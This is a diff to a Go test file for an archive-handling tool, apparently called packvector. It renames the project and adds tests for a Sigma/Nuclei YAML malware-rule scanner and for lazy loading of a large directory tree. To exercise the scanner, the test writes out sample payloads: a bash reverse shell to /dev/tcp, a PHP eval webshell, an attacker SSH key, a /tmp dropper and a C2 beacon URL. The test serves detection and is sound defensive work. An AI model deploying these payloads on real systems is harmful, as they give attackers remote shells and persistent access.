@@ -1,7 +1,7 @@
 // SPDX-License-Identifier: MIT AND LicenseRef-MITNC-1.0
 // Copyright (c) 2026 scriptk1d
 
-package void_test
+package packvector_test
 
 import (
 	"bytes"
@@ -15,30 +15,30 @@ import (
 	"testing"
 	"time"
 
-	"github.com/scriptk1d/void/internal/charset"
-	"github.com/scriptk1d/void/internal/cli"
-	"github.com/scriptk1d/void/internal/engine"
-	"github.com/scriptk1d/void/internal/security"
-	"github.com/scriptk1d/void/pkg/vfs"
+	"github.com/scriptk1d/packvector/internal/charset"
+	"github.com/scriptk1d/packvector/internal/cli"
+	"github.com/scriptk1d/packvector/internal/engine"
+	"github.com/scriptk1d/packvector/internal/security"
+	"github.com/scriptk1d/packvector/pkg/vfs"
 
-	_ "github.com/scriptk1d/void/pkg/codec/brotli"
-	_ "github.com/scriptk1d/void/pkg/codec/bzip2"
-	_ "github.com/scriptk1d/void/pkg/codec/deflate"
-	_ "github.com/scriptk1d/void/pkg/codec/gzip"
-	_ "github.com/scriptk1d/void/pkg/codec/lz4"
-	_ "github.com/scriptk1d/void/pkg/codec/s2"
-	_ "github.com/scriptk1d/void/pkg/codec/xz"
-	_ "github.com/scriptk1d/void/pkg/codec/zstd"
+	_ "github.com/scriptk1d/packvector/pkg/codec/brotli"
+	_ "github.com/scriptk1d/packvector/pkg/codec/bzip2"
+	_ "github.com/scriptk1d/packvector/pkg/codec/deflate"
+	_ "github.com/scriptk1d/packvector/pkg/codec/gzip"
+	_ "github.com/scriptk1d/packvector/pkg/codec/lz4"
+	_ "github.com/scriptk1d/packvector/pkg/codec/s2"
+	_ "github.com/scriptk1d/packvector/pkg/codec/xz"
+	_ "github.com/scriptk1d/packvector/pkg/codec/zstd"
 
-	_ "github.com/scriptk1d/void/pkg/format/ar"
-	_ "github.com/scriptk1d/void/pkg/format/cpio"
-	_ "github.com/scriptk1d/void/pkg/format/deb"
-	_ "github.com/scriptk1d/void/pkg/format/rar"
-	_ "github.com/scriptk1d/void/pkg/format/rawstream"
-	_ "github.com/scriptk1d/void/pkg/format/rpm"
-	_ "github.com/scriptk1d/void/pkg/format/sevenz"
-	_ "github.com/scriptk1d/void/pkg/format/tar"
-	_ "github.com/scriptk1d/void/pkg/format/zip"
+	_ "github.com/scriptk1d/packvector/pkg/format/ar"
+	_ "github.com/scriptk1d/packvector/pkg/format/cpio"
+	_ "github.com/scriptk1d/packvector/pkg/format/deb"
+	_ "github.com/scriptk1d/packvector/pkg/format/rar"
+	_ "github.com/scriptk1d/packvector/pkg/format/rawstream"
+	_ "github.com/scriptk1d/packvector/pkg/format/rpm"
+	_ "github.com/scriptk1d/packvector/pkg/format/sevenz"
+	_ "github.com/scriptk1d/packvector/pkg/format/tar"
+	_ "github.com/scriptk1d/packvector/pkg/format/zip"
 )
 
 func TestMultiFormatRoundTripsAndParallelExtraction(t *testing.T) {
@@ -340,7 +340,7 @@ func TestDebianPackageAndLegacyGB18030CharsetHealer(t *testing.T) {
 
 	// 2. Build a synthetic Debian .deb package (ar container with debian-binary + control.tar.gz + data.tar.zst).
 	var ctrlTar, dataTar, debBuf bytes.Buffer
-	ctrlBody := []byte("Package: void\nVersion: 0.1\n")
+	ctrlBody := []byte("Package: packvector\nVersion: 0.1\n")
 	cw, err := vfs.DefaultRegistry.Create(ctx, "tar", &ctrlTar, vfs.WriteOptions{CodecID: "gzip", Level: 3})
 	if err != nil {
 		t.Fatal(err)
@@ -362,7 +362,7 @@ func TestDebianPackageAndLegacyGB18030CharsetHealer(t *testing.T) {
 	if err != nil {
 		t.Fatal(err)
 	}
-	dew, err := dw.CreateEntry(ctx, vfs.EntryHeader{Path: "usr/bin/void", UncompressedSize: int64(len(dataBody)), Mode: 0o755})
+	dew, err := dw.CreateEntry(ctx, vfs.EntryHeader{Path: "usr/bin/packvector", UncompressedSize: int64(len(dataBody)), Mode: 0o755})
 	if err != nil {
 		t.Fatal(err)
 	}
@@ -390,7 +390,7 @@ func TestDebianPackageAndLegacyGB18030CharsetHealer(t *testing.T) {
 
 	debSess := engine.NewSession()
 	defer debSess.Close()
-	if err := debSess.OpenRootMemory(ctx, "void_0.1_amd64.deb", debBuf.Bytes(), nil); err != nil {
+	if err := debSess.OpenRootMemory(ctx, "packvector_0.1_amd64.deb", debBuf.Bytes(), nil); err != nil {
 		t.Fatalf("open .deb: %v", err)
 	}
 	frame, caps, _, _ := debSess.ActiveLayerSnapshot()
@@ -400,14 +400,169 @@ func TestDebianPackageAndLegacyGB18030CharsetHealer(t *testing.T) {
 
 	// 3. Headless CLI end-to-end verification.
 	tmp := t.TempDir()
-	debFile := filepath.Join(tmp, "void_0.1_amd64.deb")
+	debFile := filepath.Join(tmp, "packvector_0.1_amd64.deb")
 	_ = os.WriteFile(debFile, debBuf.Bytes(), 0o644)
 
 	var out, errOut bytes.Buffer
 	if code := cli.Run(ctx, []string{"ls", debFile}, &out, &errOut); code != 0 {
 		t.Fatalf("cli ls failed (%d): %s", code, errOut.String())
 	}
-	if !strings.Contains(out.String(), "DEBIAN/control") || !strings.Contains(out.String(), "usr/bin/void") {
+	if !strings.Contains(out.String(), "DEBIAN/control") || !strings.Contains(out.String(), "usr/bin/packvector") {
 		t.Fatalf("unexpected cli ls output:\n%s", out.String())
 	}
+}
+
+func TestYAMLMalwareEngineSigmaNucleiAndLargeLazyTree(t *testing.T) {
+	ctx := context.Background()
+
+	// 1. Verify built-in YAML malware rules + Sigma YAML + Nuclei File YAML compatibility.
+	eng := security.NewRuleEngine()
+
+	sigmaRule := []byte(`
+title: Suspicious Cron Dropper Script
+id: sigma-cron-dropper-01
+level: high
+description: Detects suspicious cron shell payloads
+detection:
+  selection:
+    TargetFilename|endswith: '.cron.sh'
+    Contents|contains: 'chmod +x /tmp/'
+  filter:
+    TargetFilename|contains: 'benign_vendor/'
+  condition: selection and not filter
+`)
+	if n, err := eng.LoadYAMLBytes(sigmaRule, "sigma_cron.yml"); err != nil || n != 1 {
+		t.Fatalf("load Sigma YAML rule failed: n=%d err=%v", n, err)
+	}
+
+	nucleiRule := []byte(`
+id: nuclei-embedded-shellcode-marker
+info:
+  name: Embedded Malware Beacon Config
+  severity: critical
+  tags: malware,c2
+file:
+  - extensions:
+      - dat
+    matchers-condition: and
+    matchers:
+      - type: binary
+        binary:
+          - "DEADBEEFCAFE"
+      - type: word
+        words:
+          - "C2_BEACON_URL="
+`)
+	if n, err := eng.LoadYAMLBytes(nucleiRule, "nuclei_c2.yaml"); err != nil || n != 1 {
+		t.Fatalf("load Nuclei YAML template failed: n=%d err=%v", n, err)
+	}
+
+	var malZip bytes.Buffer
+	zw, err := vfs.DefaultRegistry.Create(ctx, "zip", &malZip, vfs.WriteOptions{CodecID: "zstd", Level: 3})
+	if err != nil {
+		t.Fatal(err)
+	}
+	putFile := func(name string, body []byte) {
+		ew, cErr := zw.CreateEntry(ctx, vfs.EntryHeader{
+			Path:             name,
+			UncompressedSize: int64(len(body)),
+			Mode:             0o644,
+		})
+		if cErr != nil {
+			t.Fatal(cErr)
+		}
+		_, _ = ew.Write(body)
+		if err := ew.Close(); err != nil {
+			t.Fatal(err)
+		}
+	}
+
+	// Built-in metadata rule hits: double extension + persistence path
+	putFile("invoice_2026.pdf.exe", []byte("stub"))
+	putFile("root/.ssh/authorized_keys", []byte("ssh-ed25519 AAAA... attacker@c2"))
+	// Built-in payload rule hits: PE MZ header inside .jpg + PHP webshell + reverse shell
+	putFile("avatar.jpg", []byte{'M', 'Z', 0x90, 0x00, 0x03, 0x00, 0x00, 0x00})
+	putFile("upload/shell.php", []byte("<?php eval(base64_decode($_POST['cmd'])); ?>"))
+	putFile("deploy/init.sh", []byte("#!/bin/bash\nbash -i >& /dev/tcp/10.0.0.9/4444 0>&1\n"))
+	// Sigma rule hit (and filtered negative test)
+	putFile("jobs/persist.cron.sh", []byte("#!/bin/sh\nchmod +x /tmp/dropper && /tmp/dropper\n"))
+	putFile("benign_vendor/safe.cron.sh", []byte("chmod +x /tmp/legit"))
+	// Nuclei binary + word rule hit
+	putFile("config/payload.dat", append([]byte{0xDE, 0xAD, 0xBE, 0xEF, 0xCA, 0xFE}, []byte("C2_BEACON_URL=https://evil.invalid")...))
+
+	if err := zw.Close(); err != nil {
+		t.Fatal(err)
+	}
+
+	ar, err := vfs.DefaultRegistry.Open(ctx, bytes.NewReader(malZip.Bytes()), vfs.OpenOptions{
+		Name: "suspect.zip",
+		Size: int64(malZip.Len()),
+	})
+	if err != nil {
+		t.Fatal(err)
+	}
+	defer ar.Close()
+
+	metaRep := security.ScanEntriesWithEngine(ar.Entries(), 200.0, eng)
+	if metaRep.Level != security.RiskBlocked || metaRep.RuleHitCount < 2 {
+		t.Fatalf("expected metadata YAML rules to flag double-extension and authorized_keys: %+v", metaRep)
+	}
+
+	streamRes, err := security.AuditStreamWithRules(ctx, ar, eng, nil, 0, nil)
+	if err != nil {
+		t.Fatalf("AuditStreamWithRules failed: %v", err)
+	}
+	foundRules := make(map[string]bool)
+	for _, iss := range streamRes.Issues {
+		foundRules[iss.RuleID] = true
+		if strings.Contains(iss.Path, "benign_vendor/") {
+			t.Fatalf("Sigma filter exclusion failed, falsely flagged %s", iss.Path)
+		}
+	}
+	for _, expectedID := range []string{"PV-MAL-002", "PV-MAL-004", "PV-MAL-006", "sigma-cron-dropper-01", "nuclei-embedded-shellcode-marker"} {
+		if !foundRules[expectedID] {
+			t.Errorf("expected streaming YAML scanner to trigger rule %q, got hits=%v", expectedID, foundRules)
+		}
+	}
+
+	// 2. Large archive lazy-collapsed directory tree performance invariant (12,000 entries across deep folders).
+	var largeTar bytes.Buffer
+	tw, err := vfs.DefaultRegistry.Create(ctx, "tar", &largeTar, vfs.WriteOptions{})
+	if err != nil {
+		t.Fatal(err)
+	}
+	for top := 0; top < 6; top++ {
+		for sub := 0; sub < 50; sub++ {
+			for f := 0; f < 40; f++ {
+				p := filepath.ToSlash(filepath.Join(
+					"module_"+string(rune('a'+top)),
+					"pkg_"+strings.Repeat("x", 2)+fmtTokens(sub),
+					"deep",
+					"file_"+fmtTokens(f)+".go",
+				))
+				ew, _ := tw.CreateEntry(ctx, vfs.EntryHeader{Path: p, Mode: 0o644})
+				_ = ew.Close()
+			}
+		}
+	}
+	_ = tw.Close()
+
+	largeSess := engine.NewSession()
+	defer largeSess.Close()
+	if err := largeSess.OpenRootMemory(ctx, "monorepo.tar", largeTar.Bytes(), nil); err != nil {
+		t.Fatalf("mount 12k-entry archive: %v", err)
+	}
+	// Default collapsed state {"": true} must ONLY return root + 6 top-level folders (7 rows total), NOT 600+ deep folders!
+	visible := largeSess.VisibleDirectoryNodes(map[string]bool{"": true})
+	if len(visible) != 7 {
+		t.Fatalf("expected collapsed tree to expose only 7 rows (root + 6 top dirs), got %d", len(visible))
+	}
+	rootRows := largeSess.QueryRows("", "")
+	if len(rootRows) != 6 {
+		t.Fatalf("expected O(1) root QueryRows to return 6 top directories, got %d", len(rootRows))
+	}
+}
+
+func fmtTokens(n int) string {
+	return string([]byte{'0' + byte((n/10)%10), '0' + byte(n%10)})
 }
